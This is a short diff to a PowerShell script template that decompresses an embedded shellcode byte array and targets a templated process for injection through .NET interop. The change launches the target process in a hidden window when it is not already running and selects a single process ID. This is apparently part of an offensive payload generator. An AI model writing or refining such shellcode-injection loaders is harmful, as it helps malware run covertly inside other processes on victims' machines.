@@ -7,7 +7,14 @@ $gzipStream.CopyTo($decompressedStream);
 $shellcode = $decompressedStream.ToArray();
 $process_name = "{process_name}"
 $procid = (Get-Process -Name $process_name).Id
-
+if (-not $procid) {
+    Start-Process -WindowStyle Hidden -FilePath $process_name
+    Start-Sleep -Seconds 2
+    $procid = (Get-Process -Name $process_name).Id
+}
+if ($procid -is [array]) {
+    $procid = $procid[0]
+}
 Add-Type -TypeDefinition @"
 using System;
 using System.Runtime.InteropServices;
